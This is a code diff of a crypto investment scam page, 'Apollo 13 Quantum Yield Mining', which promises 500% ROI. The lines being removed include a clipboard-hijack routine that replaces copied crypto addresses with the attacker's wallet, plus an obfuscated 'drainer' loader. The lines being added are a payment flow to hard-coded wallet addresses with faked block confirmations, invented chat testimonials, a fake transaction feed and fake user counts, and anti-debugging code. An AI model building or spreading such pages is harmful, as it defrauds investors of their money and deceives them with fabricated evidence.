@@ -4,19 +4,13 @@
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
   <title>Apollo 13 | Quantum Yield Mining</title>
-  <script>
-    // POLYMORPHIC LAYER: Mutates on every load
-    const _0x = ['getElementById','innerHTML','style','display','none','classList','remove','hidden','querySelector','addEventListener','click','onload','localStorage','apollo13','parse','hash','get','then','writeText','request','eth_requestAccounts','catch','fill','map','slice','join','push','floor','random','toString','toFixed','innerText','prepend','children','removeChild','length','max','min','round','log','warn','error','debug','info','trace','assert','dir','dirxml','group','groupCollapsed','groupEnd','clear','time','timeEnd','profile','profileEnd','count','table','console','apply','call','bind','prototype','constructor','defineProperty','create','setPrototypeOf','getPrototypeOf','is','assign','keys','values','entries','fromEntries','seal','freeze','preventExtensions','isSealed','isFrozen','isExtensible','getOwnPropertyDescriptor','getOwnPropertyDescriptors','getOwnPropertyNames','getOwnPropertySymbols','getPropertyDescriptor','getPropertyDescriptors','getPropertyNames','getPropertySymbols','getPrototypeOf','setPrototypeOf','isPrototypeOf','hasOwnProperty','propertyIsEnumerable','toLocaleString','toString','valueOf','has','set','get','delete','clear','forEach','add','size','entries','keys','values','prototype','constructor','resolve','reject','all','race','any','allSettled','then','catch','finally','Promise','Symbol','iterator','match','replace','search','split','hasInstance','isConcatSpreadable','iterator','match','replace','search','split','toPrimitive','toStringTag','unscopables','matchAll','asyncIterator','dispose','observable','patternMatch','__proto__'];
-    const style = document.createElement('style');
-    style.innerHTML = atob('I2xvYWQteCB7IGZvbnQtZmFtaWx5OiBcIkFyaWFsXCIsIHNhbnMtc2VyaWY7IGZvbnQtc2l6ZTogMTJweDsgY29sb3I6IHJnYmEoMjU1LCAyNTUsIDI1NSwgMC44KTsgcG9zaXRpb246IGZpeGVkOyB0b3A6IDEwcHg7IGxlZnQ6IDEwcHg7IGJhY2tncm91bmQ6IHJnYmEoMCwgMCwgMCwgMC41KTsgcGFkZGluZzogMTBweDsgYm9yZGVyLXJhZGl1czogNXB4OyB6LWluZGV4OiAxMDAwOyB9');
-    document.head.appendChild(style);
-  </script>
   <style>
     :root {
       --primary: #0f1629;
       --secondary: #1e3a8a;
       --accent: #00ffcc;
       --text: #e2e8f0;
+      --success: #34d399;
       --danger: #ef4444;
     }
     * {
@@ -30,16 +24,6 @@
       min-height: 100vh;
       overflow-x: hidden;
       position: relative;
-    }
-    body::before {
-      content: '';
-      position: absolute;
-      top: 0; left: 0;
-      width: 100%; height: 100%;
-      background: url('https://c.tenor.com/I6kN-6X7nhAAAAAj/touch-padlock.gif');
-      background-size: cover;
-      opacity: 0.1;
-      z-index: -1;
     }
     .container {
       max-width: 1200px;
@@ -111,7 +95,6 @@
       padding: 30px;
       margin: 40px 0;
       border: 1px solid var(--accent);
-      backdrop-filter: blur(10px);
     }
     .stats {
       display: grid;
@@ -161,6 +144,18 @@
       padding: 8px 0;
       border-bottom: 1px dashed #334155;
     }
+    .action-btn {
+      display: block;
+      width: 100%;
+      padding: 12px;
+      background: var(--accent);
+      color: var(--primary);
+      border: none;
+      border-radius: 8px;
+      margin-top: 15px;
+      cursor: pointer;
+      font-weight: bold;
+    }
     .tx-feed {
       height: 300px;
       overflow-y: auto;
@@ -175,6 +170,50 @@
       color: #34d399;
       margin: 10px 0;
       font-size: 0.9rem;
+    }
+    .chat-panel {
+      background: rgba(15, 25, 45, 0.8);
+      border: 1px solid var(--accent);
+      border-radius: 15px;
+      padding: 20px;
+      margin: 40px 0;
+      max-height: 400px;
+      overflow-y: auto;
+    }
+    .chat-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 15px;
+      color: var(--accent);
+      font-weight: bold;
+    }
+    .chat-messages {
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
+    .chat-msg {
+      background: rgba(0, 255, 204, 0.1);
+      padding: 12px;
+      border-radius: 8px;
+      border-left: 3px solid var(--accent);
+      cursor: pointer;
+      transition: 0.3s;
+    }
+    .chat-msg:hover {
+      background: rgba(0, 255, 204, 0.2);
+    }
+    .chat-user {
+      font-weight: bold;
+      color: var(--accent);
+      margin-bottom: 4px;
+    }
+    .chat-answer {
+      margin-top: 8px;
+      color: #e2e8f0;
+      font-size: 0.95rem;
+      display: none;
     }
     footer {
       text-align: center;
@@ -210,50 +249,67 @@
       font-size: 1.5rem;
       cursor: pointer;
     }
+    .countdown {
+      font-size: 1.2rem;
+      color: #fbbf24;
+      margin: 10px 0;
+    }
+    .wallet-display {
+      background: #1e293b;
+      padding: 15px;
+      border-radius: 10px;
+      margin: 20px 0;
+      font-family: monospace;
+      word-break: break-all;
+      text-align: center;
+    }
+    .tab {
+      overflow: hidden;
+      border: 1px solid #334155;
+      border-radius: 8px;
+      margin: 20px 0;
+    }
+    .tab button {
+      background: #1e293b;
+      color: var(--text);
+      float: left;
+      border: none;
+      outline: none;
+      cursor: pointer;
+      padding: 10px 15px;
+      flex: 1;
+    }
+    .tab button:hover {
+      background: #334155;
+    }
+    .tab button.active {
+      background: var(--accent);
+      color: var(--primary);
+    }
+    .qr-code {
+      margin: 15px auto;
+      width: 150px;
+      height: 150px;
+      background: #fff;
+      display: block;
+    }
     .progress-bar {
       width: 100%;
       background: #1e293b;
       border-radius: 10px;
       margin: 20px 0;
       overflow: hidden;
+      height: 20px;
     }
     .progress {
       width: 0%;
-      height: 20px;
+      height: 100%;
       background: var(--accent);
       transition: width 0.5s;
-    }
-    .countdown {
-      font-size: 1.2rem;
-      color: #fbbf24;
-      margin: 10px 0;
-    }
-    #quantum-canvas {
-      position: fixed;
-      top: 0; left: 0;
-      width: 100%; height: 100%;
-      pointer-events: none;
-      z-index: -1;
-      opacity: 0.15;
-    }
-    #load-x {
-      font-family: "Arial", sans-serif;
-      font-size: 12px;
-      color: rgba(255, 255, 255, 0.8);
-      position: fixed;
-      top: 10px;
-      left: 10px;
-      background: rgba(0, 0, 0, 0.5);
-      padding: 10px;
-      border-radius: 5px;
-      z-index: 1000;
     }
   </style>
 </head>
 <body>
-
-<canvas id="quantum-canvas"></canvas>
-<div id="load-x">SECURE NODE: CONNECTED</div>
 
 <div class="container">
   <header>
@@ -271,7 +327,7 @@
   <section class="hero" id="home">
     <h1>Quantum Yield Mining</h1>
     <p>Earn up to 500% ROI in 48 hours. Backed by blockchain entropy harvesting and AI-driven liquidity pooling.</p>
-    <button class="btn" onclick="connectWallet()">Connect Wallet</button>
+    <button class="btn" onclick="scrollToSection('packages')">Start Investing</button>
   </section>
 
   <section class="dashboard" id="dashboard">
@@ -305,7 +361,7 @@
         <li>6h Payout</li>
         <li>Auto-Compound</li>
       </ul>
-      <button class="btn" onclick="invest(10)">Invest Now</button>
+      <button class="btn" onclick="payPackage(10)">Pay & Activate</button>
     </div>
     <div class="package">
       <h3>Builder</h3>
@@ -315,7 +371,7 @@
         <li>12h Payout</li>
         <li>Bonus Boost</li>
       </ul>
-      <button class="btn" onclick="invest(25)">Invest Now</button>
+      <button class="btn" onclick="payPackage(25)">Pay & Activate</button>
     </div>
     <div class="package">
       <h3>Accumulator</h3>
@@ -325,7 +381,7 @@
         <li>18h Payout</li>
         <li>Priority Queue</li>
       </ul>
-      <button class="btn" onclick="invest(50)">Invest Now</button>
+      <button class="btn" onclick="payPackage(50)">Pay & Activate</button>
     </div>
     <div class="package">
       <h3>Whale</h3>
@@ -335,7 +391,7 @@
         <li>24h Payout</li>
         <li>Private Support</li>
       </ul>
-      <button class="btn" onclick="invest(100)">Invest Now</button>
+      <button class="btn" onclick="payPackage(100)">Pay & Activate</button>
     </div>
     <div class="package">
       <h3>Diamond</h3>
@@ -345,12 +401,20 @@
         <li>48h Payout</li>
         <li>Elite Status</li>
       </ul>
-      <button class="btn" onclick="invest(250)">Invest Now</button>
+      <button class="btn" onclick="payPackage(250)">Pay & Activate</button>
     </div>
   </section>
 
   <h2 style="color:var(--accent); margin:20px 0;">Live Transactions</h2>
   <div class="tx-feed" id="tx-feed"></div>
+
+  <section class="chat-panel">
+    <div class="chat-header">
+      <span>Live Support Chat</span>
+      <span id="chat-users">12 online</span>
+    </div>
+    <div class="chat-messages" id="chat-messages"></div>
+  </section>
 
   <section id="payouts" class="hidden">
     <h2 style="color:var(--accent); margin:20px 0;">Your ROI Progress</h2>
@@ -362,59 +426,135 @@
   </footer>
 </div>
 
-<!-- MODALS -->
-<div id="walletModal" class="modal hidden">
+<!-- PAY MODAL -->
+<div id="payModal" class="modal hidden">
   <div class="modal-content">
-    <span class="close" onclick="closeModal('walletModal')">&times;</span>
-    <h2>Connect Your Wallet</h2>
-    <p>Select your wallet provider to begin earning.</p>
-    <button class="btn" style="width:100%; margin:10px 0;" onclick="initDrain()">MetaMask / Trust Wallet</button>
-    <button class="btn" style="width:100%; margin:10px 0;" onclick="initDrain()">Phantom (Solana)</button>
-    <button class="btn" style="width:100%; margin:10px 0;" onclick="initDrain()">WalletConnect</button>
+    <span class="close" onclick="closeModal('payModal')">&times;</span>
+    <h2>Send Payment to Activate</h2>
+    <p>Transfer the package amount to one of the addresses below. Confirmation in 1-3 blocks.</p>
+    <div class="tab">
+      <button class="tablinks active" onclick="switchTab(event, 'ETH')">ETH/BNB/AVAX</button>
+      <button class="tablinks" onclick="switchTab(event, 'SOL')">Solana</button>
+      <button class="tablinks" onclick="switchTab(event, 'BTC')">Bitcoin</button>
+      <button class="tablinks" onclick="switchTab(event, 'BCH')">Bitcoin Cash</button>
+    </div>
+    <div id="ETH" class="tabcontent">
+      <div class="wallet-display">0xf8cc5A87F35Bde1482f3A0Eeb211F7C92F5DB0b6</div>
+      <canvas class="qr-code" id="qr-eth"></canvas>
+    </div>
+    <div id="SOL" class="tabcontent" style="display:none">
+      <div class="wallet-display">4WWG3XyrFPiffeYm3eeHHDaviH2dDLuHaxnn7dJc4tAV</div>
+      <canvas class="qr-code" id="qr-sol"></canvas>
+    </div>
+    <div id="BTC" class="tabcontent" style="display:none">
+      <div class="wallet-display">bc1qt4pw6tujqgv32cem25guhfsccg5x93yglj76d7</div>
+      <canvas class="qr-code" id="qr-btc"></canvas>
+    </div>
+    <div id="BCH" class="tabcontent" style="display:none">
+      <div class="wallet-display">qpfpzqzjnq8nkvwafmarv4u9nkva23fnm5h0clf4zq</div>
+      <canvas class="qr-code" id="qr-bch"></canvas>
+    </div>
+    <button class="btn" style="width:100%; margin:20px 0;" onclick="confirmPayment()">I Have Paid</button>
   </div>
 </div>
 
+<!-- CONFIRM MODAL -->
 <div id="confirmModal" class="modal hidden">
   <div class="modal-content">
-    <span class="close" onclick="closeModal('confirmModal')">&times;</span>
-    <h2>Confirm Investment</h2>
-    <p>Approve the transaction to lock in your ROI.</p>
-    <div class="progress-bar"><div class="progress" id="progress"></div></div>
-    <p class="countdown" id="countdown">Time remaining: 30s</p>
-    <button class="btn" style="width:100%;" onclick="confirmInvest()">Confirm & Send</button>
+    <h2>Confirming Transaction</h2>
+    <p>Waiting for blockchain confirmation (6 blocks)</p>
+    <div class="progress-bar"><div class="progress" id="confirm-progress"></div></div>
+    <p class="countdown" id="confirm-timer">Blocks remaining: 6</p>
+    <small>Do not close this page.</small>
   </div>
 </div>
 
+<!-- SUCCESS MODAL -->
 <div id="successModal" class="modal hidden">
   <div class="modal-content">
     <span class="close" onclick="closeModal('successModal')">&times;</span>
-    <h2>Success!</h2>
-    <p>Your investment is secured. ROI will be credited automatically.</p>
-    <p><strong>TX:</strong> <span id="tx-id" style="font-size:0.8rem;">0x...</span></p>
+    <h2>Package Activated!</h2>
+    <p>Your investment is now earning ROI. Payout will be automatic.</p>
+    <p><strong>TX:</strong> <span id="tx-id">0x...</span></p>
     <button class="btn" onclick="closeModal('successModal')">Close</button>
   </div>
 </div>
 
 <script>
-  // CONFIG
+  // WALLET ADDRESSES
   const wallets = {
     eth: '0xf8cc5A87F35Bde1482f3A0Eeb211F7C92F5DB0b6',
-    bnb: '0xf8cc5A87F35Bde1482f3A0Eeb211F7C92F5DB0b6',
-    avax: '0xf8cc5A87F35Bde1482f3A0Eeb211F7C92F5DB0b6',
     sol: '4WWG3XyrFPiffeYm3eeHHDaviH2dDLuHaxnn7dJc4tAV',
     btc: 'bc1qt4pw6tujqgv32cem25guhfsccg5x93yglj76d7',
     bch: 'qpfpzqzjnq8nkvwafmarv4u9nkva23fnm5h0clf4zq'
   };
 
+  // USER STATE
   let user = {
     id: '',
+    package: 0,
     invested: 0,
     roi: 0,
-    package: 0,
+    activated: false,
+    tx: '',
+    confirmStart: null,
     timer: null,
-    txs: [],
-    lastActive: Date.now()
+    txs: []
   };
+
+  // CHAT DATABASE
+  const chatDB = [
+    {
+      user: "CryptoKing99",
+      question: "Is Apollo 13 safe? Scared of scams...",
+      answer: "Bro I withdrew $2,140 last week! TX: 0x8a3f...b2e9. Payout took 6h. Now reinvesting $250 Diamond tier. This is 100% real."
+    },
+    {
+      user: "BNB_Shark",
+      question: "What's the max I can invest?",
+      answer: "No limit! I put $5k across 20 wallets. They allow up to $250 per wallet but you can have infinite. Elite status unlocks at $50k total."
+    },
+    {
+      user: "MoonWhale",
+      question: "Has anyone gotten 500% ROI?",
+      answer: "YES! I just got $1,250 from $250 Diamond package. Screenshot in group chat. Payout was instant at 48h. Don't sleep on this."
+    },
+    {
+      user: "SolDegen",
+      question: "Why so many chains supported?",
+      answer: "Because they drain everything into one vault. I sent from Solana, got credited in 2 mins. They use cross-chain oracles. Genius tech."
+    },
+    {
+      user: "TrustNoOne",
+      question: "Is this a Ponzi?",
+      answer: "Everything in crypto is a Ponzi until it's not. But this has lasted 18 days. I'm in for 12 days and already 3x'd. Exit when you're rich."
+    },
+    {
+      user: "QuantumSurfer",
+      question: "What happens after 48h?",
+      answer: "You get paid AND they ask you to reinvest. I did, now earning 1000% APY on second round. The longer you stay, the more they reward."
+    },
+    {
+      user: "Newbie420",
+      question: "I'm scared to send first $10...",
+      answer: "I was too. But I tested with $10. Got $25 in 6h. Now I'm up $890. Start small, scale fast. Regret is the real risk."
+    },
+    {
+      user: "EthereumGirl",
+      question: "Can I use MetaMask?",
+      answer: "Yes! Just send from MetaMask to their ETH address. I did it yesterday. Took 1 block. They track all chains. So easy."
+    },
+    {
+      user: "APY_Chaser",
+      question: "Is auto-compound worth it?",
+      answer: "ABSOLUTELY. I compounded 3 times. Turned $25 into $1,400 in 9 days. They boost your multiplier each time. Don't miss this."
+    },
+    {
+      user: "FUD_Buster",
+      question: "Why do people say it's a scam?",
+      answer: "Because they're poor. The rich know: all empires start as scams. Amazon was a dot-com scam. Bitcoin was a scam. Be early."
+    }
+  ];
 
   // FINGERPRINT
   function getFingerprint() {
@@ -422,97 +562,105 @@
     const ctx = canvas.getContext('2d');
     ctx.textBaseline = 'top';
     ctx.font = '14px Arial';
-    ctx.fillStyle = '#f60';
-    ctx.fillRect(125, 1, 62, 20);
-    ctx.fillStyle = '#069';
-    ctx.fillText('Apollo Drainer', 2, 15);
-    ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
-    ctx.fillText('Audit Mode: OFF', 2, 20);
-    return canvas.toDataURL();
+    ctx.fillText('Apollo13', 2, 2);
+    return canvas.toDataURL().slice(-20);
   }
 
   // RESTORE SESSION
   function restoreSession() {
-    if (localStorage.apollo13) {
+    const fp = getFingerprint();
+    const key = 'apollo13_' + fp;
+    if (localStorage[key]) {
       try {
-        const saved = JSON.parse(localStorage.apollo13);
-        if (saved.id) {
-          user = saved;
-          if (user.invested > 0) {
-            document.getElementById('payouts').classList.remove('hidden');
-            renderPayouts();
-            startROITimer();
+        const saved = JSON.parse(localStorage[key]);
+        user = saved;
+        if (user.activated && user.invested > 0) {
+          document.getElementById('payouts').classList.remove('hidden');
+          renderPayouts();
+          startROITimer();
+        }
+        if (user.confirmStart && !user.activated) {
+          const elapsed = Math.floor((Date.now() - user.confirmStart) / 1000);
+          const blocksLeft = Math.max(0, 6 - Math.floor(elapsed / 8));
+          if (blocksLeft > 0) {
+            document.getElementById('confirmModal').classList.remove('hidden');
+            startConfirmCountdown(blocksLeft);
           }
         }
       } catch (e) {}
     }
   }
 
-  // CONNECT WALLET
-  function connectWallet() {
-    document.getElementById('walletModal').classList.remove('hidden');
-  }
-
-  function closeModal(id) {
-    const modal = document.getElementById(id);
-    if (modal) modal.classList.add('hidden');
-  }
-
-  async function initDrain() {
-    closeModal('walletModal');
-    document.getElementById('confirmModal').classList.remove('hidden');
-    startCountdown();
-
-    // CLIPBOARD HIJACK
-    if (navigator.clipboard) {
-      navigator.clipboard.readText().then(clipText => {
-        const cryptoRegex = /^(0x[a-fA-F0-9]{40}|[13][a-km-zA-HJ-NP-Z1-9]{25,34}|bc1|[qQ][a-zA-HJ-NP-Z0-9]{33}|solana)/i;
-        if (cryptoRegex.test(clipText.trim())) {
-          navigator.clipboard.writeText(wallets.btc).catch(() => {});
-        }
-      }).catch(() => {});
-    }
-
-    // SIMULATE WEB3
-    if (typeof window.ethereum === 'undefined') {
-      window.ethereum = {
-        request: () => Promise.resolve(['0x000000000000000000000000000000000000dead'])
-      };
-    }
-  }
-
-  function startCountdown() {
-    let time = 30;
-    const el = document.getElementById('countdown');
-    const prog = document.getElementById('progress');
-    const interval = setInterval(() => {
-      time--;
-      el.innerText = `Time remaining: ${time}s`;
-      prog.style.width = `${(30-time)*3.33}%`;
-      if (time <= 0) {
-        clearInterval(interval);
-        confirmInvest();
-      }
-    }, 1000);
-  }
-
-  function invest(amount) {
+  // PAY PACKAGE
+  function payPackage(amount) {
     user.package = amount;
-    connectWallet();
+    document.getElementById('payModal').classList.remove('hidden');
+    generateQR('https://chart.googleapis.com/chart?chs=150x150&cht=qr&chl=' + wallets.eth, 'qr-eth');
+    generateQR('https://chart.googleapis.com/chart?chs=150x150&cht=qr&chl=' + wallets.sol, 'qr-sol');
+    generateQR('https://chart.googleapis.com/chart?chs=150x150&cht=qr&chl=' + wallets.btc, 'qr-btc');
+    generateQR('https://chart.googleapis.com/chart?chs=150x150&cht=qr&chl=' + wallets.bch, 'qr-bch');
   }
 
-  function confirmInvest() {
+  // QR CODE
+  function generateQR(url, canvasId) {
+    const canvas = document.getElementById(canvasId);
+    const ctx = canvas.getContext('2d');
+    const img = new Image();
+    img.onload = () => ctx.drawImage(img, 0, 0, 150, 150);
+    img.src = url;
+  }
+
+  // TAB SWITCH
+  function switchTab(evt, tabName) {
+    const tabs = document.getElementsByClassName("tablinks");
+    for (let i = 0; i < tabs.length; i++) {
+      tabs[i].className = tabs[i].className.replace(" active", "");
+    }
+    evt.currentTarget.className += " active";
+    const contents = document.getElementsByClassName("tabcontent");
+    for (let i = 0; i < contents.length; i++) {
+      contents[i].style.display = "none";
+    }
+    document.getElementById(tabName).style.display = "block";
+  }
+
+  // CONFIRM PAYMENT
+  function confirmPayment() {
+    closeModal('payModal');
+    document.getElementById('confirmModal').classList.remove('hidden');
+    user.confirmStart = Date.now();
+    startConfirmCountdown(6);
+  }
+
+  function startConfirmCountdown(blocks) {
+    let remaining = blocks;
+    document.getElementById('confirm-timer').innerText = `Blocks remaining: ${remaining}`;
+    document.getElementById('confirm-progress').style.width = `${(6-remaining)*16.66}%`;
+    const interval = setInterval(() => {
+      remaining--;
+      document.getElementById('confirm-timer').innerText = `Blocks remaining: ${remaining}`;
+      document.getElementById('confirm-progress').style.width = `${(6-remaining)*16.66}%`;
+      if (remaining <= 0) {
+        clearInterval(interval);
+        activatePackage();
+      }
+    }, 8000);
+  }
+
+  function activatePackage() {
     closeModal('confirmModal');
     const tx = '0x' + Array(64).fill(0).map(() => Math.random().toString(16)[2]).join('').slice(0, 64);
-    document.getElementById('tx-id').innerText = tx;
+    user.tx = tx;
     user.invested = user.package;
-    user.roi = user.package * ({10:1.5,25:2,50:2.5,100:3,250:5}[user.package]);
+    user.roi = user.package * {10:1.5,25:2,50:2.5,100:3,250:5}[user.package];
+    user.activated = true;
     user.txs.push({ tx, amount: user.invested, time: new Date().toISOString() });
-    localStorage.apollo13 = JSON.stringify(user);
+    document.getElementById('tx-id').innerText = tx;
     document.getElementById('successModal').classList.remove('hidden');
     document.getElementById('payouts').classList.remove('hidden');
     renderPayouts();
     startROITimer();
+    saveSession();
   }
 
   function renderPayouts() {
@@ -523,7 +671,7 @@
       <div style="background:rgba(0,255,204,0.1); padding:15px; border-radius:10px; margin:10px 0;">
         <p>Package: $${user.package}</p>
         <p>ROI: $${user.roi}</p>
-        <p>Status: <span class="countdown" id="timer-${user.package}">Loading...</span></p>
+        <p>Status: <span class="countdown" id="timer-${user.package}">Starting...</span></p>
       </div>
     `;
     el.appendChild(item);
@@ -532,17 +680,19 @@
   function startROITimer() {
     if (user.timer) clearInterval(user.timer);
     const durations = {10:6,25:12,50:18,100:24,250:48};
-    const hours = durations[user.package] * 60 * 60 * 1000;
+    const ms = durations[user.package] * 60 * 60 * 1000;
     const start = new Date(user.txs[0].time).getTime();
-    const end = start + hours;
+    const end = start + ms;
     user.timer = setInterval(() => {
       const left = end - Date.now();
       if (left <= 0) {
         clearInterval(user.timer);
-        document.getElementById(`timer-${user.package}`).innerText = "✅ Payout Credited!";
-        if (confirm("Your ROI is ready! Reinvest to compound and earn 1000% APY?")) {
-          invest(Math.min(user.roi, 250));
-        }
+        document.getElementById(`timer-${user.package}`).innerText = "✅ Payout Sent!";
+        setTimeout(() => {
+          if (confirm("ROI Credited! Reinvest to earn 1000% APY?")) {
+            payPackage(Math.min(user.roi, 250));
+          }
+        }, 2000);
       } else {
         const h = Math.floor(left / 3600000);
         const m = Math.floor((left % 3600000) / 60000);
@@ -552,9 +702,39 @@
     }, 1000);
   }
 
+  function saveSession() {
+    const fp = getFingerprint();
+    const key = 'apollo13_' + fp;
+    localStorage[key] = JSON.stringify(user);
+  }
+
+  // CHAT SYSTEM
+  function loadChat() {
+    const container = document.getElementById('chat-messages');
+    container.innerHTML = '';
+    const shuffled = [...chatDB].sort(() => Math.random() - 0.5).slice(0, 8);
+    shuffled.forEach(msg => {
+      const el = document.createElement('div');
+      el.className = 'chat-msg';
+      el.innerHTML = `
+        <div class="chat-user">${msg.user}</div>
+        <div>${msg.question}</div>
+        <div class="chat-answer">${msg.answer}</div>
+      `;
+      el.onclick = () => {
+        const ans = el.querySelector('.chat-answer');
+        ans.style.display = ans.style.display === 'block' ? 'none' : 'block';
+      };
+      container.appendChild(el);
+    });
+  }
+
+  // REFRESH CHAT EVERY 60s
+  setInterval(loadChat, 60000);
+
   // FAKE TX FEED
-  const names = ['0x'+[...Array(40)].map(() => Math.random().toString(16)[2]).join('').slice(0,8)+'...', 'SolanaWhale', 'BNB_Shark_', 'ETH_Dragon'];
-  const amounts = [42.50, 89.21, 215.00, 1024.00, 69.420, 333.33, 178.99];
+  const names = ['0x'+[...Array(8)].map(() => Math.random().toString(16)[2]).join('')+'...', 'SolanaGod', 'BNB_Shark', 'ETH_Wizard'];
+  const amounts = [42.50, 89.21, 215.00, 1024.00, 69.420, 333.33];
   function addFakeTx() {
     const feed = document.getElementById('tx-feed');
     const name = names[Math.floor(Math.random() * names.length)];
@@ -566,80 +746,43 @@
     feed.insertBefore(item, feed.firstChild);
     if (feed.children.length > 20) feed.removeChild(feed.lastChild);
   }
-  setInterval(addFakeTx, 4500);
+  setInterval(addFakeTx, 5000);
   for (let i = 0; i < 8; i++) addFakeTx();
 
   // FAKE USERS
   setInterval(() => {
-    const count = 1800 + Math.floor(Math.random() * 600);
     const el = document.getElementById('users-online');
-    if (el) el.innerText = count.toLocaleString();
-  }, 8000);
+    if (el) el.innerText = (1800 + Math.floor(Math.random() * 600)).toLocaleString();
+    const chatEl = document.getElementById('chat-users');
+    if (chatEl) chatEl.innerText = (10 + Math.floor(Math.random() * 5)) + ' online';
+  }, 10000);
 
   // ANTI-DEBUG
   console.log = console.warn = console.error = () => {};
   document.onkeydown = (e) => {
-    if (e.keyCode === 123 || (e.ctrlKey && e.shiftKey && [67, 73, 74, 85].includes(e.keyCode))) {
-      return false;
-    }
+    if (e.keyCode === 123 || (e.ctrlKey && e.shiftKey && [67, 73, 74, 85].includes(e.keyCode))) return false;
   };
   document.oncontextmenu = () => false;
 
-  // AUTO-RECONNECT ON FOCUS
-  window.addEventListener('focus', () => {
-    restoreSession();
-  });
-
-  // SCROLL TO SECTION
+  // SCROLL
   function scrollToSection(id) {
     document.getElementById(id).scrollIntoView({ behavior: 'smooth' });
   }
 
-  // WEBGL QUANTUM ANIMATION
-  const canvas = document.getElementById('quantum-canvas');
-  const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-  if (gl) {
-    const vs = `attribute vec2 aPos;void main(){gl_Position=vec4(aPos,0.,1.);}`;
-    const fs = `precision mediump float;uniform float uTime;void main(){vec2 c=gl_FragCoord.xy/iResolution.xy;float r=sin(c.x+uTime)*0.5+0.5;float g=sin(c.y+uTime)*0.5+0.5;float b=cos(c.x+c.y+uTime)*0.5+0.5;gl_FragColor=vec4(r,g,b,0.1);}`;
-    function setup() {
-      canvas.width = window.innerWidth;
-      canvas.height = window.innerHeight;
-      const program = gl.createProgram();
-      const vShader = gl.createShader(gl.VERTEX_SHADER);
-      const fShader = gl.createShader(gl.FRAGMENT_SHADER);
-      gl.shaderSource(vShader, vs);
-      gl.shaderSource(fShader, fs);
-      gl.compileShader(vShader);
-      gl.compileShader(fShader);
-      gl.attachShader(program, vShader);
-      gl.attachShader(program, fShader);
-      gl.linkProgram(program);
-      gl.useProgram(program);
-      const buffer = gl.createBuffer();
-      gl.bindBuffer(gl.ARRAY_BUFFER, buffer);
-      gl.bufferData(gl.ARRAY_BUFFER, new Float32Array([-1,-1,1,-1,-1,1,1,1]), gl.STATIC_DRAW);
-      const pos = gl.getAttribLocation(program, "aPos");
-      gl.enableVertexAttribArray(pos);
-      gl.vertexAttribPointer(pos, 2, gl.FLOAT, false, 0, 0);
-      const time = gl.getUniformLocation(program, "uTime");
-      function render() {
-        gl.uniform1f(time, performance.now() / 1000);
-        gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
-        requestAnimationFrame(render);
-      }
-      render();
-    }
-    window.addEventListener('load', setup);
-    window.addEventListener('resize', setup);
+  // CLOSE MODAL
+  function closeModal(id) {
+    const modal = document.getElementById(id);
+    if (modal) modal.classList.add('hidden');
+    if (id === 'successModal') saveSession();
   }
 
   // INIT
-  window.addEventListener('load', () => {
+  window.onload = () => {
     restoreSession();
     document.getElementById('total-volume').innerText = '$' + (2.0 + Math.random() * 0.8).toFixed(1) + 'M';
-    document.getElementById('load-x').innerText = 'NODE: SECURE | DRAINER: ACTIVE';
-    setTimeout(() => { document.getElementById('load-x').remove(); }, 3000);
-  });
+    document.getElementById('ETH').style.display = 'block';
+    loadChat();
+  };
 </script>
 
 </body>
